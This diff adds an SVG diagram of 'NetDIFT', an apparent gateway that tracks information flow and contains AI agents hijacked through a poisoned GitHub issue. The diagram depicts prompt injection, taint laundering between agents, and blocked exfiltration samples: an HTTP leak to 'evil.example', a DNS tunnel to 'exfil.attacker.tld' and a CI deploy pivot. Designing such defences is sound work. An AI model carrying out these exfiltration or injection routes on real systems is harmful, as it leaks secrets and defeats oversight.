@@ -1,0 +1,114 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1120 490" width="1120" height="490" role="img" aria-label="NetDIFT Dynamic Information Flow Tracking and Capability Attenuation Flow">
+  <defs>
+    <linearGradient id="bg" x1="0%" y1="0%" x2="100%" y2="100%">
+      <stop offset="0%" stop-color="#0b1120"/>
+      <stop offset="100%" stop-color="#0f172a"/>
+    </linearGradient>
+    <marker id="arrowGreen" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#10b981"/>
+    </marker>
+    <marker id="arrowAmber" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#f59e0b"/>
+    </marker>
+    <marker id="arrowRose" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#f43f5e"/>
+    </marker>
+    <marker id="arrowCyan" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#38bdf8"/>
+    </marker>
+  </defs>
+
+  <rect width="1120" height="490" rx="14" fill="url(#bg)" stroke="#1e293b" stroke-width="1.5"/>
+
+  <!-- Header -->
+  <text x="32" y="42" fill="#f8fafc" font-family="ui-sans-serif, system-ui, -apple-system, sans-serif" font-size="22" font-weight="700">NetDIFT</text>
+  <text x="136" y="42" fill="#94a3b8" font-family="ui-sans-serif, system-ui, -apple-system, sans-serif" font-size="14">Network-Layer Dynamic Information Flow Tracking &amp; Monotonic Capability Attenuation for AI Agents</text>
+  <rect x="905" y="20" width="185" height="28" rx="14" fill="#0c4a6e" stroke="#38bdf8" stroke-width="1"/>
+  <text x="997" y="38" text-anchor="middle" fill="#bae6fd" font-family="ui-monospace, monospace" font-size="12" font-weight="600">ZERO LLM-AS-A-JUDGE</text>
+  <line x1="32" y1="60" x2="1088" y2="60" stroke="#1e293b" stroke-width="1"/>
+
+  <!-- Left Column: Agent A & Lattice Progression -->
+  <rect x="32" y="82" width="275" height="196" rx="10" fill="#111827" stroke="#f59e0b" stroke-width="1.5"/>
+  <text x="48" y="106" fill="#fbbf24" font-family="ui-sans-serif, system-ui, sans-serif" font-size="13" font-weight="700">HIJACKED INTERNAL AGENT A</text>
+  <text x="48" y="126" fill="#94a3b8" font-family="ui-monospace, monospace" font-size="11">Monotonic 2D Lattice L = I × C</text>
+
+  <rect x="48" y="138" width="243" height="32" rx="6" fill="#064e3b" stroke="#10b981" stroke-width="1"/>
+  <text x="58" y="158" fill="#6ee7b7" font-family="ui-monospace, monospace" font-size="11">1. Start: (Trusted, Public)</text>
+
+  <rect x="48" y="180" width="243" height="36" rx="6" fill="#1e3a8a" stroke="#38bdf8" stroke-width="1"/>
+  <text x="58" y="196" fill="#bae6fd" font-family="ui-monospace, monospace" font-size="10.5">2. Reads vault.internal/db</text>
+  <text x="58" y="210" fill="#7dd3fc" font-family="ui-monospace, monospace" font-size="10.5">   ⊔ (Trusted, Confidential)</text>
+
+  <rect x="48" y="226" width="243" height="40" rx="6" fill="#4c0519" stroke="#f43f5e" stroke-width="1.4"/>
+  <text x="58" y="242" fill="#fecdd3" font-family="ui-monospace, monospace" font-size="10.5">3. Reads poisoned github issue</text>
+  <text x="58" y="257" fill="#fb7185" font-family="ui-monospace, monospace" font-size="10.5" font-weight="700">   ⊔ LETHAL TRIFECTA (Untrusted, Conf)</text>
+
+  <!-- Peer Agent B (Multi-Agent Worm Containment) -->
+  <rect x="32" y="310" width="275" height="150" rx="10" fill="#111827" stroke="#38bdf8" stroke-width="1.5"/>
+  <text x="48" y="334" fill="#38bdf8" font-family="ui-sans-serif, system-ui, sans-serif" font-size="13" font-weight="700">CLEAN PEER AGENT B (A2A)</text>
+  <text x="48" y="354" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="11">Agent A tries taint laundering:</text>
+  <text x="48" y="372" fill="#94a3b8" font-family="ui-monospace, monospace" font-size="10.5">POST agent-b.internal/delegate</text>
+  <rect x="48" y="384" width="243" height="30" rx="6" fill="#312e81" stroke="#818cf8" stroke-width="1"/>
+  <text x="58" y="403" fill="#c7d2fe" font-family="ui-monospace, monospace" font-size="10.5">HMAC X-NetDIFT-Provenance ⊔</text>
+  <text x="48" y="434" fill="#fda4af" font-family="ui-monospace, monospace" font-size="11" font-weight="600">Agent B inherits LETHAL TRIFECTA</text>
+  <text x="48" y="450" fill="#fb7185" font-family="ui-monospace, monospace" font-size="10.5">Delegated deploy → 403 BLOCKED</text>
+
+  <!-- Center Box: NetDIFT Wire Gateway -->
+  <rect x="366" y="82" width="380" height="378" rx="12" fill="#0f172a" stroke="#38bdf8" stroke-width="1.8"/>
+  <rect x="366" y="82" width="380" height="34" rx="12" fill="#0c4a6e"/>
+  <rect x="366" y="104" width="380" height="12" fill="#0c4a6e"/>
+  <text x="556" y="104" text-anchor="middle" fill="#e0f2fe" font-family="ui-sans-serif, system-ui, sans-serif" font-size="13.5" font-weight="700">NETDIFT WIRE GATEWAY (RUST)</text>
+
+  <rect x="386" y="130" width="340" height="68" rx="8" fill="#1e293b" stroke="#818cf8" stroke-width="1.2"/>
+  <text x="400" y="150" fill="#c7d2fe" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">1. Cross-Agent Provenance Verifier</text>
+  <text x="400" y="169" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">Constant-time HMAC-SHA256 X-NetDIFT-Provenance</text>
+  <text x="400" y="185" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">Monotonic join ⊔ + max-hop guard (fail-closed)</text>
+
+  <rect x="386" y="210" width="340" height="82" rx="8" fill="#1e293b" stroke="#f43f5e" stroke-width="1.2"/>
+  <text x="400" y="230" fill="#fda4af" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">2. Deterministic Capability Attenuator</text>
+  <text x="400" y="249" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">• Biba: drop control-plane writes &amp; MCP exec</text>
+  <text x="400" y="265" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">• BLP Trifecta: drop non-allowlisted egress</text>
+  <text x="400" y="281" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">• Query-string &amp; MCP JSON-RPC tools/call inspection</text>
+
+  <rect x="386" y="304" width="340" height="64" rx="8" fill="#1e293b" stroke="#f59e0b" stroke-width="1.2"/>
+  <text x="400" y="324" fill="#fcd34d" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">3. RFC 1035 UDP DNS Entropy Guard</text>
+  <text x="400" y="343" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">Shannon entropy + label length + allowlist</text>
+  <text x="400" y="359" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">REFUSED (RCODE=5) on secret DNS tunneling</text>
+
+  <rect x="386" y="380" width="340" height="64" rx="8" fill="#1e293b" stroke="#10b981" stroke-width="1.2"/>
+  <text x="400" y="400" fill="#6ee7b7" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">4. Scoped Human Declassification</text>
+  <text x="400" y="419" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">Single-use HMAC token (jti replay guard)</text>
+  <text x="400" y="435" fill="#cbd5e1" font-family="ui-monospace, monospace" font-size="10.5">Exact session + method + host + path/tool</text>
+
+  <!-- Right Column: Deterministic Containment Verdicts -->
+  <rect x="804" y="82" width="284" height="82" rx="10" fill="#4c0519" fill-opacity="0.55" stroke="#f43f5e" stroke-width="1.5"/>
+  <text x="820" y="105" fill="#fb7185" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">403 KILLED · HTTP EXFILTRATION</text>
+  <text x="820" y="124" fill="#fecdd3" font-family="ui-monospace, monospace" font-size="10.5">GET evil.example/pixel?leak=db_sk...</text>
+  <text x="820" y="142" fill="#94a3b8" font-family="ui-monospace, monospace" font-size="10.5">Rule: trifecta_egress_lock (~18µs)</text>
+
+  <rect x="804" y="178" width="284" height="82" rx="10" fill="#4c0519" fill-opacity="0.55" stroke="#f43f5e" stroke-width="1.5"/>
+  <text x="820" y="201" fill="#fb7185" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">403 KILLED · CI/CD &amp; MCP PIVOT</text>
+  <text x="820" y="220" fill="#fecdd3" font-family="ui-monospace, monospace" font-size="10.5">POST ci.internal/deploy · deploy_release</text>
+  <text x="820" y="238" fill="#94a3b8" font-family="ui-monospace, monospace" font-size="10.5">Rule: biba_control_plane / mcp_write</text>
+
+  <rect x="804" y="274" width="284" height="82" rx="10" fill="#78350f" fill-opacity="0.40" stroke="#f59e0b" stroke-width="1.5"/>
+  <text x="820" y="297" fill="#fbbf24" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">REFUSED · DNS ENTROPY TUNNEL</text>
+  <text x="820" y="316" fill="#fde68a" font-family="ui-monospace, monospace" font-size="10.5">64625f70726f64....exfil.attacker.tld</text>
+  <text x="820" y="334" fill="#94a3b8" font-family="ui-monospace, monospace" font-size="10.5">Rule: dns_entropy_exfil (RCODE=5)</text>
+
+  <rect x="804" y="370" width="284" height="90" rx="10" fill="#064e3b" fill-opacity="0.35" stroke="#10b981" stroke-width="1.5"/>
+  <text x="820" y="393" fill="#34d399" font-family="ui-sans-serif, system-ui, sans-serif" font-size="12.5" font-weight="700">AUDITED · HUMAN DECLASSIFY</text>
+  <text x="820" y="412" fill="#d1fae5" font-family="ui-monospace, monospace" font-size="10.5">1x scoped approval · Replay → 403</text>
+  <text x="820" y="430" fill="#94a3b8" font-family="ui-monospace, monospace" font-size="10.5">ECS v8.11 JSONL · Loopback UI :8091</text>
+  <text x="820" y="446" fill="#6ee7b7" font-family="ui-monospace, monospace" font-size="10.5">Clean Agents: 0.0% FPR · 100% Recall</text>
+
+  <!-- Arrows -->
+  <path d="M 307 180 L 363 180" stroke="#f59e0b" stroke-width="2" marker-end="url(#arrowAmber)"/>
+  <path d="M 307 386 L 363 386" stroke="#38bdf8" stroke-width="2" marker-end="url(#arrowCyan)"/>
+  <path d="M 170 278 L 170 307" stroke="#818cf8" stroke-width="2" stroke-dasharray="4,3" marker-end="url(#arrowCyan)"/>
+
+  <path d="M 746 123 L 800 123" stroke="#f43f5e" stroke-width="2" marker-end="url(#arrowRose)"/>
+  <path d="M 746 219 L 800 219" stroke="#f43f5e" stroke-width="2" marker-end="url(#arrowRose)"/>
+  <path d="M 746 315 L 800 315" stroke="#f59e0b" stroke-width="2" marker-end="url(#arrowAmber)"/>
+  <path d="M 746 415 L 800 415" stroke="#10b981" stroke-width="2" marker-end="url(#arrowGreen)"/>
+</svg>
